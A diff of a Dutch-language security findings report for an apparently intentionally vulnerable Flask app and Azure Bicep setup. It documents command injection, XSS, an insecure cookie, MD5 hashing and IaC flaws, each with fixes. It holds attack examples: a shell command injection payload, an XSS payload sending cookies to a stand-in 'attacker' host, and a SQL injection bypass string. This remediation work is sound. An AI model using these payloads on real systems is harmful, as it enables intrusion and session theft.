@@ -7,57 +7,88 @@
 
 ## Overzicht bevindingen
 
-| ID | Scanner | Bestand | Lijn | Kwetsbaarheid | CVSS | Status |
-|----|---------|---------|------|---------------|------|--------|
-| F-01 | Semgrep + ZAP | `app/app.py` | 69 | SQL Injection — login | 9.8 | Open |
-| F-02 | Semgrep + ZAP | `app/app.py` | 106 | SQL Injection — zoekfunctie | 9.8 | Open |
-| F-03 | Semgrep + Gitleaks | `app/app.py` | 16 | Hardcoded Flask secret_key | 8.1 | Open |
-| F-04 | Checkov | `infrastructure/bicep/` | — | Key Vault soft delete uitgeschakeld | 6.5 | Open |
-| F-05 | Checkov | `infrastructure/bicep/` | — | App Service zonder HTTPS-only | 7.5 | Open |
-| F-06 | Manueel | `infrastructure/bicep/main.bicep` | 71 | Managed Identity Contributor-rol op RG | 8.8 | Open |
+| ID | Scanner | Bestand | Kwetsbaarheid | CVSS | Status |
+|----|---------|---------|---------------|------|--------|
+| F-01 | Semgrep | `app/app.py` (`/diagnostics`) | Command injection / RCE (CWE-78) | 9.8 | Open |
+| F-02 | ZAP + Semgrep | `app/app.py` + templates | Reflected & stored XSS (CWE-79) | 8.8 | Open |
+| F-03 | Semgrep + Gitleaks | `app/app.py` | Hardcoded Flask secret_key (CWE-798) | 7.5 | Open |
+| F-04 | Manueel | `app/app.py` | Session-cookie zonder HttpOnly (CWE-1004) | 6.5 | Open |
+| F-05 | Manueel | `app/init_db.sql` | Zwakke wachtwoord-hashing: ongezouten MD5 (CWE-916) | 7.5 | Open |
+| F-06 | Checkov | `infrastructure/bicep/` | Key Vault soft delete uit + App Service zonder HTTPS-only | 7.5 | Open |
+| F-07 | Manueel | `infrastructure/bicep/main.bicep` | Managed Identity Contributor-rol op RG (T1078.004) | 8.8 | Open |
 
 ---
 
-## F-01 / F-02 — SQL Injection (CWE-89, OWASP A03)
+## F-01 — Command injection / RCE (CWE-78, OWASP A03)
 
 ### Kwetsbare code
 ```python
-# app.py:69 — login
-query = f"SELECT * FROM users WHERE username = '{username}' AND password = '{password}'"
-cursor.execute(query)
-
-# app.py:106 — zoekfunctie
-query = f"SELECT * FROM patients WHERE name LIKE '%{search}%'"
-cursor.execute(query)
+# app.py — /diagnostics
+host = request.form.get('host', '')
+output = subprocess.check_output("getent hosts " + host, shell=True, ...)
 ```
 
 ### Aanval
 ```
-username: ' OR '1'='1' --
-→ SELECT * FROM users WHERE username = '' OR '1'='1' --' AND password = '...'
-→ Altijd True → authenticatie volledig omzeild
+host: localhost; python3 -c "import sqlite3;print(...users...)"
+→ shell voert uit:  getent hosts localhost; python3 -c "..."
+→ Remote code execution → volledige users-tabel gedumpt
 ```
+Zie `red-team/tools/cmd_exploit.py`.
 
 ### Geremiatieerde code
 ```python
-# login — geparametriseerde query
-cursor.execute(
-    "SELECT * FROM users WHERE username = ? AND password = ?",
-    (username, password)
-)
-
-# zoekfunctie — geparametriseerde query
-cursor.execute(
-    "SELECT * FROM patients WHERE name LIKE ?",
-    (f"%{search}%",)
-)
+import subprocess, re
+host = request.form.get('host', '')
+if not re.fullmatch(r'[A-Za-z0-9.\-]{1,253}', host):   # input-allowlist
+    abort(400)
+# Geen shell: argumentlijst voorkomt command injection
+output = subprocess.run(["getent", "hosts", host],
+                        capture_output=True, text=True, timeout=10).stdout
 ```
 
 ### Verificatie
-Na de fix:
-- Semgrep vindt geen `sql-injection-fstring` meer → job groen
-- ZAP vindt geen SQL injection meer → job groen
-- Security gate: deployment toegestaan
+- Semgrep vindt geen `subprocess ... shell=True` met invoer meer → job groen
+- `cmd_exploit.py` krijgt geen output meer terug → RCE geblokkeerd
+
+---
+
+## F-02 — Reflected & stored XSS (CWE-79, OWASP A03)
+
+### Kwetsbare code
+```python
+# app.py — reflected: msg op /login
+render_template('login.html', msg=request.args.get('msg', ''))
+```
+```jinja
+{# login.html / notes.html / dashboard.html — invoer zonder escaping #}
+{{ msg | safe }}        {{ n[1] | safe }}        {{ announcement | safe }}
+```
+
+### Aanval
+```
+/login?msg=<script>new Image().src='http://attacker/steal?c='+document.cookie</script>
+→ script voert uit in de browser van het slachtoffer
+→ session-cookie (zonder HttpOnly, zie F-04) wordt geëxfiltreerd → sessieovername
+```
+Zie `red-team/tools/live_capture.py`.
+
+### Geremiatieerde code
+```jinja
+{# Verwijder | safe — Jinja escapet dan automatisch #}
+{{ msg }}   {{ n[1] }}   {{ announcement }}
+```
+```python
+# Verdediging in de diepte: Content-Security-Policy-header
+@app.after_request
+def set_csp(resp):
+    resp.headers['Content-Security-Policy'] = "default-src 'self'; script-src 'self'"
+    return resp
+```
+
+### Verificatie
+- ZAP vindt geen *Cross Site Scripting (Reflected)* meer → job groen
+- `live_capture.py` vangt geen cookie meer op → sessieovername geblokkeerd
 
 ---
 
@@ -103,7 +134,58 @@ Na de fix:
 
 ---
 
-## F-04 — Key Vault soft delete (Checkov CKV_AZURE_131)
+## F-04 — Session-cookie zonder HttpOnly (CWE-1004, OWASP A05)
+
+### Kwetsbare code
+```python
+# app.py
+app.config['SESSION_COOKIE_HTTPONLY'] = False   # cookie leesbaar via document.cookie
+```
+Zonder HttpOnly kan de XSS-payload (F-02) `document.cookie` uitlezen en exfiltreren.
+
+### Geremiatieerde code
+```python
+app.config.update(
+    SESSION_COOKIE_HTTPONLY=True,   # niet leesbaar voor JavaScript
+    SESSION_COOKIE_SECURE=True,     # enkel over HTTPS
+    SESSION_COOKIE_SAMESITE='Lax',  # beperkt cross-site verzending
+)
+```
+
+### Verificatie
+- `document.cookie` bevat de sessie niet meer → XSS kan hem niet stelen
+
+---
+
+## F-05 — Zwakke wachtwoord-hashing: ongezouten MD5 (CWE-916, OWASP A02)
+
+### Kwetsbare opslag
+```sql
+-- init_db.sql — wachtwoorden als ongezouten MD5
+INSERT INTO users VALUES ('admin', '0192023a7bbd73250516f069df18b500', 'admin');
+```
+MD5 is snel en ongezouten → triviaal te kraken met een woordenlijst
+(`hashcat -m 0`, zie `red-team/tools/hash_cracker.py`): 7/7 accounts gekraakt.
+
+### Geremiatieerde code
+```python
+# Opslag: bcrypt met per-gebruiker salt
+import bcrypt
+hashed = bcrypt.hashpw(password.encode(), bcrypt.gensalt())
+
+# Login: constant-time verificatie
+if bcrypt.checkpw(password.encode(), stored_hash):
+    ...
+```
+
+### Verificatie
+- `hash_cracker.py` kraakt de bcrypt-hashes niet binnen redelijke tijd (werkfactor)
+
+---
+
+## F-06 — Key Vault soft delete + App Service HTTPS-only (Checkov)
+
+### F-06a — Key Vault soft delete (CKV_AZURE_131)
 
 ### Probleem
 Key Vault heeft `enableSoftDelete: false` → als een aanvaller secrets verwijdert, zijn ze permanent weg en niet herstelbaar.
@@ -121,7 +203,7 @@ resource keyVault 'Microsoft.KeyVault/vaults@2023-07-01' = {
 
 ---
 
-## F-05 — App Service zonder HTTPS-only (Checkov CKV_AZURE_189)
+### F-06b — App Service zonder HTTPS-only (CKV_AZURE_189)
 
 ### Probleem
 App Service staat HTTP toe → credentials kunnen in plaintext worden onderschept.
@@ -137,7 +219,7 @@ resource webApp 'Microsoft.Web/sites@2023-01-01' = {
 
 ---
 
-## F-06 — Managed Identity Contributor-rol (manueel, T1078.004)
+## F-07 — Managed Identity Contributor-rol (manueel, T1078.004)
 
 ### Probleem
 ```
@@ -166,9 +248,9 @@ var roleDefinitionId = 'acdd72a7-3385-48ef-bd42-f606fba81ae7' // Reader
 | Voor fix | Na fix |
 |----------|--------|
 | Gitleaks: FAIL | Gitleaks: PASS |
-| Semgrep: FAIL (2 findings) | Semgrep: PASS |
+| Semgrep: FAIL (command injection + hardcoded secret + `\| safe`) | Semgrep: PASS |
 | Trivy: PASS | Trivy: PASS |
-| ZAP: FAIL (SQL injection) | ZAP: PASS |
+| ZAP: FAIL (reflected XSS) | ZAP: PASS |
 | Checkov: FAIL | Checkov: PASS |
 | **Security gate: GEBLOKKEERD** | **Security gate: DEPLOYMENT TOEGESTAAN** |
 
